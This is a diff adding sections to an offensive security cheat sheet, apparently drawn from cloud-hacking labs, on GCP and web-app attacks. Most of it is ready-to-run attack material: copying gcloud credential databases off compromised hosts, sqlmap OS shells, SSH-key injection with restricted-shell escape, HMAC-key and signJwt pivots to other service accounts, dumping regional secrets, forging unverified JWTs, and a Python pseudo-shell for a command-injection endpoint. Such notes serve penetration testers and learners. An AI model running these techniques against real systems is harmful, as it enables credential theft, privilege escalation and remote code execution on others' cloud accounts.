@@ -69,20 +69,28 @@
 
 **[GCP / Google Workspace](#gcp--google-workspace)**
 - [AWS → GCP Mapping](#aws--gcp-mapping)
-- [Credentials & Setup](#credentials--setup-2)
+- [Credentials & Setup](#credentials--setup-2) — [gcloud local state loot](#post-exploitation--gclouds-own-local-state-on-a-compromised-host)
+- [sqlmap `--os-shell` on GCP web app](#sqlmap---os-shell-on-a-gcp-hosted-web-app--gcloud-recon)
 - [SSRF → GCP Metadata Server (Gopher bypass)](#ssrf--gcp-metadata-server-gopher-bypass)
-- [Cloud Storage (GCS) — REST API enumeration](#cloud-storage-gcs--rest-api-enumeration) — [gsutil/gcloud storage CLI](#gsutil--gcloud-storage--cli-quick-reference)
+- [Cloud Storage (GCS) — REST API enumeration](#cloud-storage-gcs--rest-api-enumeration) — [gsutil/gcloud storage CLI](#gsutil--gcloud-storage--cli-quick-reference) · [HMAC keys](#hmac-keys--s3-compatible-auth-path-separate-from-iamoauth) · [hmacKeyAdmin lateral movement](#rolesstoragehmackeyadmin--lateral-movement-primitive-not-just-self-service)
+- [Cloud Asset Inventory](#cloud-asset-inventory--wide-resource-recon-cloudassetviewer)
 - [GCS — Bucket/Object Name Bruteforce](#gcs--bucketobject-name-bruteforce-no-listing-permission)
-- [IAM Permission Fuzzing (testIamPermissions)](#iam-permission-fuzzing-testiampermissions)
+- [IAM Permission Fuzzing (testIamPermissions)](#iam-permission-fuzzing-testiampermissions) — [gcp_perm_checker.py alt tool](#alternative-brute-tool--gcp_perm_checkerpy-exe-cut3-fork)
 - [Artifact Registry](#artifact-registry-gcps-ecr-equivalent) — [TruffleHog on Docker](#trufflehog-on-docker-images) · [Credential chaining](#credential-chaining)
 - [Exposed .git → credential mining](#exposed-git--credential-mining)
-- [Service Account Impersonation](#service-account-impersonation-serviceaccounttokencreator--gcps-stsassumerole) — [Implicit Delegation chains](#implicit-delegation--multi-hop-chains-iamserviceaccountsimplicitdelegation)
+- [Service Account Impersonation](#service-account-impersonation-serviceaccounttokencreator--gcps-stsassumerole) — [Implicit Delegation chains](#implicit-delegation--multi-hop-chains-iamserviceaccountsimplicitdelegation) · [Resource-level permission sweep](#resource-level-dangerous-permission-sweep-across-all-service-accounts-in-a-project) · [signJwt](#signjwt--sign-arbitrary-claims-as-target-sa-stronger-than-a-single-generateaccesstoken-hop)
 - [Cloud Functions — source code retrieval](#cloud-functions--source-code-retrieval)
 - [Cloud Source Repositories](#cloud-source-repositories-gcps-codecommit-equivalent)
 - [Secret Manager](#secret-manager-gcps-secrets-manager-equivalent)
-- [Cloud SQL](#cloud-sql)
+- [Cloud SQL](#cloud-sql) — [Creds in userLabels](#credentials-leaked-in-instance-userlabels-gcloud-sql-instances-describe)
+- [GCE SSH key injection + restricted shell escape](#gce-ssh-key-injection--restricted-shell-escape-computeinstancessetmetadata)
+- [SSH Pivoting — SOCKS5 vs Local Forward](#ssh-pivoting--dynamic-socks5--d-vs-local-port-forward--l)
+- [Regional Secret Manager secrets](#regional-secret-manager-secrets--invisible-to-gcloud-secrets-list)
 
 **Web / Node.js Attacks**
+- [gobuster — wildcard/redirect false positives](#gobuster--wildcardredirect-false-positives)
+- [JWT — Unverified Signature / Client-Trusted Claims](#jwt--unverified-signature--client-trusted-claims)
+- [Generic GET-param RCE — persistent pseudo-shell](#generic-get-param-rce--persistent-pseudo-shell-client-side-cwd-tracking)
 - [IDOR — Insecure Direct Object Reference](#idor--insecure-direct-object-reference)
 - [SSTI / SSJI — Node.js Template Injection → RCE](#ssti--ssji--nodejs-template-injection--rce)
 - [Prototype Pollution (Node.js)](#prototype-pollution-nodejs) — [EJS RCE](#ejs-rce-via-polluted-outputfunctionname) · [Reverse shell](#reverse-shell--use-exec-not-execsync)
@@ -2766,6 +2774,84 @@ export GOOGLE_ACCESS_TOKEN=<token>
 curl -H "Authorization: Bearer $GOOGLE_ACCESS_TOKEN" "https://www.googleapis.com/storage/v1/b/<bucket>/o"
 ```
 
+### Post-exploitation — `gcloud`'s own local state on a compromised host
+`~/.config/gcloud/` on ANY host with an active `gcloud` session is worth grabbing whole, not just grepping for obvious files:
+```bash
+scp user@host:~/.config/gcloud/credentials.db ./credentials.db      # OAuth refresh tokens / GCE-type pointers
+scp user@host:~/.config/gcloud/access_tokens.db ./access_tokens.db  # cached short-lived access tokens
+sqlite3 credentials.db "select * from credentials;"    # apt install sqlite3 if missing
+```
+> `"type": "gce"` in a credentials.db row means no stored secret at all — `gcloud` on that host just re-fetches from the local metadata server every call, so the row alone doesn't let you impersonate that identity remotely; you still need the metadata SSRF/RCE on that specific host to pull a live token.
+> `scp` direction: `scp <source> <destination>` — `user@host:/remote/path local/path` downloads, reversed uploads. Passing a local directory as source (no filename) fails with "not a regular file", not a helpful hint about direction.
+
+## sqlmap `--os-shell` on a GCP-hosted web app → gcloud recon
+```bash
+sqlmap -r <request>.req --dbms=mysql --os-shell --exclude-sysdbs --batch
+```
+> `--dbms=mysql` covers MariaDB too — same wire protocol/fingerprint, sqlmap has no separate MariaDB flag.
+> Automatic webroot detection guesses combinations of URL path + common doc-root prefixes and can fail/loop on non-obvious layouts (e.g. URL `/app/x.php` but real root `/var/www/html/app/x.php` — an extra `html/` segment breaks the guess). If uploads keep 404ing, pass the real path directly: `--web-root=/var/www/html`.
+> Once in `os-shell`, `gcloud` commands fail with `Could not create directory [$HOME/.config/gcloud]: Permission denied` — the web server user (`www-data`) has no writable `$HOME`. Prefix every gcloud call: `HOME=/tmp gcloud ...` (or `export HOME=/tmp` once per os-shell session — doesn't persist between separate `os-shell>` command invocations, must re-export or keep prefixing).
+
+### sqlmap against a JSON-body login endpoint (auth bypass, not just data extraction)
+```bash
+sqlmap -u http://<target>/api/login \
+  -X POST \
+  --data='{"username":"admin","password":"x"}' \
+  -H 'Content-Type: application/json' \
+  -p username \
+  --ignore-code 401 \
+  --batch --risk=2 --level=2
+```
+> sqlmap parses JSON in `--data` automatically, but the app returning `401` on every failed-login test makes sqlmap treat ALL responses as an auth failure and abort with `not authorized (401)` before testing even starts — `--ignore-code 401` is required to make it proceed.
+> `-p username` restricts testing to one field instead of trying every JSON key — cheaper, and avoids wasting requests on fields (like `password`) that may be handled separately in app code, not concatenated into SQL.
+> **Time-based blind detection is unreliable through an SSH/proxychains tunnel** — added latency reads as a false "SLEEP triggered", then fails on confirmation ("false positive or unexploitable injection point detected"). Prefer manual boolean/comment-based payloads via Burp Repeater over an unstable pivot link rather than trusting sqlmap's time-based verdict.
+
+### Stale `$PROJECT_ID`/`gcloud config` leaking across labs — always verify before REST calls
+`gcloud config get-value project` returns whatever was last `gcloud config set project`'d — possibly from a PREVIOUS engagement/lab session, not your current target. A `testIamPermissions` REST call built from a stale `$PROJECT_ID` fails with a confusing 403 naming the WRONG project (e.g. `Required 'compute.instances.list' permission for 'projects/gr-proj-1'` while working in `gr-proj-8`). Always `echo $PROJECT_ID` (or explicitly `gcloud config set project <target>`) right before building a manual curl command — same class of gotcha as `auth/impersonate_service_account` leaking between sessions.
+
+### GCE SSH key injection + restricted shell escape (`compute.instances.setMetadata`)
+```bash
+# Confirm the permission first
+curl -s -H "Authorization: Bearer $TOKEN" -H "Content-Type: application/json" -X POST \
+  "https://compute.googleapis.com/compute/v1/projects/<project>/zones/<zone>/instances/<instance>/testIamPermissions" \
+  -d '{"permissions":["compute.instances.setMetadata"]}'
+
+# gcloud does the keygen + metadata write + connect in one shot
+gcloud compute ssh <any-username>@<instance> --zone <zone> --project <project> -- -t "bash"
+```
+> Lands you in `rbash` ("Restricted SSH shell: only 'gcloud help' is available") more often than not. Escape via the interactive pager's shell-escape (GTFOBins pattern — any allowed pager/editor/interpreter usually has one):
+```
+gcloud help
+!/bin/bash
+```
+> Once escaped, `sudo -l` is worth an immediate check — a `dev`-style throwaway account dropped by CI/onboarding scripts sometimes has `NOPASSWD: ALL`.
+
+## SSH Pivoting — Dynamic SOCKS5 (`-D`) vs Local Port Forward (`-L`)
+```bash
+ssh -N -L <local_port>:<internal_ip>:<internal_port> user@<jumpbox_ip>   # one fixed destination
+ssh -N -D <local_port> user@<jumpbox_ip>                                # any destination through the tunnel
+```
+`-D` is strictly more useful when you don't yet know every internal host/port you'll need — it opens a general SOCKS5 proxy on `127.0.0.1:<local_port>` instead of hardwiring one route.
+> To route Burp traffic (so you can intercept/modify requests, e.g. inject a WAF-bypass header) through it: **User/Project options → Connections → SOCKS Proxy** → enable, host `127.0.0.1`, port `<local_port>`. Point FoxyProxy/browser at Burp's normal listener (`127.0.0.1:8080`) as usual — Burp itself forwards onward through the SOCKS5 tunnel. Don't point the browser directly at the SOCKS5 port; that skips Burp entirely.
+> For CLI tools (sqlmap, curl, gobuster): `proxychains4 <command>`, after setting `socks5 127.0.0.1 <local_port>` in `/etc/proxychains4.conf`.
+
+## Regional Secret Manager secrets — invisible to `gcloud secrets list`
+```bash
+REGIONS=(asia-east1 asia-south1 europe-west1 us-central1 ...)   # full region list needed, no shortcut
+for region in "${REGIONS[@]}"; do
+  curl -s -H "Authorization: Bearer $TOKEN" \
+    "https://secretmanager.${region}.rep.googleapis.com/v1/projects/<project-number>/locations/${region}/secrets" \
+    | jq -r '.secrets[]?.name'
+done
+```
+> `gcloud secrets list --location=<region>` does NOT work for this (`INVALID_ARGUMENT` — the flag isn't accepted this way), and `gcloud` cannot list regional secrets at all as of writing (open Google issue). Only the direct `secretmanager.<region>.rep.googleapis.com` REST endpoint works. Resource path uses **project number**, not project ID: `projects/<number>/locations/<region>/secrets/<name>`.
+```bash
+# Read it once found:
+curl -s -H "Authorization: Bearer $TOKEN" \
+  "https://secretmanager.${region}.rep.googleapis.com/v1/projects/<number>/locations/${region}/secrets/<name>/versions/latest:access" \
+  | jq -r '.payload.data' | base64 -d
+```
+
 ## SSRF → GCP Metadata Server (Gopher bypass)
 GCP metadata server requires header `Metadata-Flavor: Google` on every request — trivial protection against SSRF where you only control the URL/path, since the vulnerable app's HTTP client sets its own headers, not yours.
 
@@ -2858,6 +2944,30 @@ gsutil cp gs://<bucket>/<object> -        # stream straight to stdout — useful
 gcloud storage ls gs://<bucket>/
 ```
 
+### HMAC keys — S3-compatible auth path, separate from IAM/OAuth
+GCS exposes a second, independent auth mechanism for S3-SDK compatibility: an access-key/secret-key pair tied to a SA, found in places like Secret Manager (`gcloud secrets versions access latest --secret=<name>`) as two lines — first is the `GOOG1E...` access key ID, second the secret. This is a long-lived credential, not a token exchange — doesn't show up in the usual `gcloud auth`/impersonation flow.
+```bash
+gsutil config -a
+# prompts for Google access key ID / secret access key → writes ~/.boto [Credentials] section
+```
+> `gsutil` silently prefers your ACTIVE `gcloud` session over the HMAC creds you just configured (says so in its own output) — `gcloud config get-value pass_credentials_to_gsutil` defaults `True`. Must explicitly flip it: `gcloud config set pass_credentials_to_gsutil false`, otherwise `gsutil ls`/`cp` keeps running as whatever SA is active via `gcloud auth`, not the HMAC identity, and permission errors reference the wrong principal (confusing to debug — the error names your gcloud SA, not the HMAC one).
+> Also check `~/.boto` on any compromised host during post-exploitation — HMAC keys sit there in plaintext, same idea as `~/.aws/credentials`.
+
+### `roles/storage.hmacKeyAdmin` — lateral movement primitive, not just self-service
+This role lets you create an HMAC key for **any** SA in the project, not just your own — a direct pivot path independent of `signJwt`/`implicitDelegation`/`actAs`. Find a target SA with interesting storage access via Cloud Asset Inventory (below), then:
+```bash
+curl -X POST -H "Authorization: Bearer $(gcloud auth print-access-token)" -H "Content-Type: application/json" \
+  "https://storage.googleapis.com/storage/v1/projects/<project-id>/hmacKeys?serviceAccountEmail=<target-sa-email>"
+```
+Returns `accessId`/`secret` for the TARGET SA immediately — no impersonation chain needed. Same `gsutil config -a` + `pass_credentials_to_gsutil false` flow as above to actually use it.
+
+## Cloud Asset Inventory — wide resource recon (`cloudasset.viewer`)
+Single API that indexes ALL resources in a project (buckets, SAs, functions, snapshots, secrets, Cloud Run services) regardless of whether you hold the per-service permission to act on them — seeing a resource here does NOT imply access to it via its own API.
+```bash
+gcloud asset search-all-resources --scope="projects/<project-id>" --filter="NOT state:DELETED" --format="table(assetType, name)"
+```
+> Scan the output for `secretmanager.googleapis.com/Secret`, `storage.googleapis.com/Bucket`, and `iam.googleapis.com/ServiceAccount` entries specifically — cheapest way to build a target list for HMAC-key pivoting or secret access attempts before individually testing each service's own API.
+
 ## GCS — Bucket/Object Name Bruteforce (no listing permission)
 Same split as S3: public/authenticated read on objects (`storage.objects.get`) does NOT imply listing (`storage.objects.list` / `storage.buckets.list`). If listing is denied, infer object/bucket existence from HTTP status codes.
 
@@ -2899,6 +3009,14 @@ iam_brute_gcp --access-token $(gcloud auth print-access-token) --project-id <pro
 ln -sf <path>/GCPBucketBrute/gcpbucketbrute.py ~/.local/bin/gcpbucketbrute
 ln -sf <path>/gcp-iam-brute/main.py ~/.local/bin/iam_brute_gcp
 ```
+
+### Alternative brute tool — `gcp_perm_checker.py` (exe-cut3 fork)
+Different wordlist/format than `iam_brute_gcp` — worth running both, they don't always surface identical hits. Takes a raw token directly, no `gcloud` session needed.
+```bash
+git clone https://github.com/exe-cut3/gcp-permissions-checker && cd gcp-permissions-checker && pip3 install -r requirements.txt
+python3 gcp_perm_checker.py --token "$(cat token.txt)" --project gr-proj-8
+```
+> Noise: results include harmless universal permissions every principal seems to get (`resourcemanager.projects.get`, `clientauthconfig.brands.get/list`, `logging.logEntries.create`) — filter mentally for anything beyond that baseline (dangerous SA permissions, `serviceAccountKeys.get/list`, storage/secret access) rather than treating every `[+]` line as a finding.
 
 ## Artifact Registry (GCP's ECR equivalent)
 ```bash
@@ -2994,6 +3112,35 @@ curl "https://www.googleapis.com/oauth2/v3/tokeninfo?access_token=<token>"
 ```
 > The resulting token is a bare bearer token, not a keyfile — `iam_brute_gcp`/`gcp-iam-brute` accepts `--access-token` directly for exactly this case (no `gcloud auth activate-service-account` possible without a keyfile).
 
+### Resource-level dangerous-permission sweep across ALL service accounts in a project
+Project-level `get-iam-policy` bindings (e.g. custom role `Staging2`) only tell you what's granted on the PROJECT resource. `implicitDelegation`/`signJwt`/`actAs`/`getAccessToken` are granted per-SA (on the SA-as-a-resource), invisible from project policy — must probe every SA found in the project bindings individually via `iam.googleapis.com`, not `cloudresourcemanager.googleapis.com`:
+```bash
+for sa in $(cat serviceaccounts.txt); do
+  curl -s -X POST -H "Authorization: Bearer $(gcloud auth print-access-token)" \
+    -H "Content-Type: application/json" \
+    -d '{"permissions": ["iam.serviceAccounts.getAccessToken","iam.serviceAccounts.signJwt","iam.serviceAccounts.implicitDelegation","iam.serviceAccounts.actAs"]}' \
+    "https://iam.googleapis.com/v1/projects/-/serviceAccounts/$sa:testIamPermissions"
+done
+```
+> Re-run this SAME loop with each new token you pivot to (`Authorization: Bearer $newtoken`) — each hop can unlock a *different* dangerous permission on a *different* SA than the one that got you there. One compromised key here chained through 4 separate SAs (staging → implicitDelegation → sql-424 → generateAccessToken(delegate) → analytics → signJwt → platform-middleware).
+
+### `signJwt` — sign arbitrary claims as target SA (stronger than a single `generateAccessToken` hop)
+Grants the right to have Google sign a JWT claiming to be issued by the target SA, using Google's own key for that SA — you never see or hold the private key.
+```bash
+export IAT=$(date +%s); export EXP=$(($IAT + 3600))
+cat > claims.json <<EOF
+{"iss": "<target-sa-email>", "scope": "https://www.googleapis.com/auth/cloud-platform", "aud": "https://oauth2.googleapis.com/token", "exp": $EXP, "iat": $IAT}
+EOF
+
+gcloud iam service-accounts sign-jwt claims.json signed-jwt.txt \
+  --iam-account=<target-sa-email> --access-token-file token.txt   # token.txt = access token of the SA that HAS signJwt on the target
+
+# Exchange the signed JWT for a real access token of the target SA (RFC 7523 jwt-bearer grant — same flow gcloud uses internally for keyfile auth)
+curl -s -X POST https://oauth2.googleapis.com/token \
+  -H "Content-Type: application/x-www-form-urlencoded" \
+  -d "grant_type=urn:ietf:params:oauth:grant-type:jwt-bearer&assertion=$(cat signed-jwt.txt)" | jq -r .access_token
+```
+
 ## Cloud Functions — source code retrieval
 ```bash
 curl -H "Authorization: Bearer <token>" \
@@ -3025,9 +3172,74 @@ mysql -h <instance-ip> -P 3306 -u <user> -p'<password>'   # MYSQL_* in DATABASE_
 > Public IP reachable directly from the internet only if the instance's authorized networks allow it — worth checking regardless, cheap to try.
 > Connection snippets found in internal docs/wikis sometimes show `-h $instance-name` (looks like a shell var, isn't one) instead of a real IP — cross-check the actual instance name/IP against `gcloud sql instances list` output rather than trusting the doc literally.
 
+### Credentials leaked in instance `userLabels` (`gcloud sql instances describe`)
+Labels are plain metadata with no access control separate from the resource itself — anyone who can `describe` the instance (just `cloudsql.instances.get`, no data-plane permission) sees every label, including ones a dev misused as secret storage:
+```bash
+gcloud sql instances describe <instance> --project=<id> --format=json | jq '.settings.userLabels'
+# password often hex-encoded to survive the labels charset restriction (labels reject many special chars):
+echo "<hex-string>" | xxd -r -p
+```
+Same class of mistake as AWS EC2 tags or k8s annotations used for secrets — always dump labels on any resource `describe`, not just the fields you expect to be interesting.
+
 ---
 
 # Web / Node.js Attacks
+
+## gobuster — wildcard/redirect false positives
+```bash
+gobuster dir -u http://<target>/ -w <wordlist> -t 50 -k
+# → "the server returns a status code that matches ... for non existing urls ... exclude the response length"
+gobuster dir -u http://<target>/ -w <wordlist> -t 50 -k --exclude-length <N>
+```
+> SPA/Next.js-style apps often 307-redirect EVERY unknown path to `/login` with the same fixed body length — gobuster's wildcard detector catches this and refuses to run until you exclude that length explicitly (it printed the length in the warning, just copy it).
+
+## JWT — Unverified Signature / Client-Trusted Claims
+If the backend decodes a JWT to read claims but doesn't verify the signature (or verifies with a different secret than it signs with), any client-modified claim is trusted as-is — no secret key needed to forge it:
+```
+1. Decode the cookie/token at jwt.io (or `python3 -c "import base64,json;print(json.loads(base64.urlsafe_b64decode('<payload_b64>'+'=='*4)))"`)
+2. Edit claims (e.g. "role":"user" → "role":"admin")
+3. Re-encode, drop it back in as the cookie — signature can be garbage/empty, doesn't matter if server never checks it
+```
+> Confirm by testing the actual authorization boundary (e.g. an `/admin/...` endpoint), not just that the app "accepts" the malformed token — some apps decode-and-trust for display but still gate real actions elsewhere.
+
+## Generic GET-param RCE — persistent pseudo-shell (client-side cwd tracking)
+For a `?cmd=` (or similar) endpoint where the backend spawns a NEW shell process per request (no `cd` state persists server-side):
+```python
+#!/usr/bin/env python3
+import requests
+
+HOST = "http://<target>"
+ENDPOINT = "/api/admin/<endpoint>"
+HEADERS = {"Cookie": "<auth-cookie>"}
+
+def send(cmd: str) -> dict:
+    resp = requests.get(f"{HOST}{ENDPOINT}", params={"cmd": cmd}, headers=HEADERS, timeout=15)
+    resp.raise_for_status()
+    return resp.json()   # adjust to actual response shape ({"stdout":...,"stderr":...,"exitCode":...})
+
+def main() -> None:
+    cwd = send("pwd")["stdout"].strip()
+    print(f"connected — {cwd}")
+    while True:
+        cmd = input(f"www-data@target:{cwd}$ ").strip()
+        if cmd in ("exit", "quit"):
+            break
+        if cmd.startswith("cd "):
+            data = send(f"cd {cwd} && cd {cmd[3:].strip()} && pwd")
+            if data.get("exitCode") == 0:
+                cwd = data["stdout"].strip()
+            else:
+                print(data.get("stderr") or "cd failed")
+            continue
+        data = send(f"cd {cwd} && {cmd}")
+        print(data.get("stdout") or data.get("stderr") or "")
+
+if __name__ == "__main__":
+    main()
+```
+> Key idea: prepend `cd <tracked_cwd> &&` to every command client-side, and intercept `cd` specially to update the tracked path via a follow-up `pwd` — the ONLY way to fake a persistent shell when the backend has no session state.
+
+---
 
 ## IDOR — Insecure Direct Object Reference
 
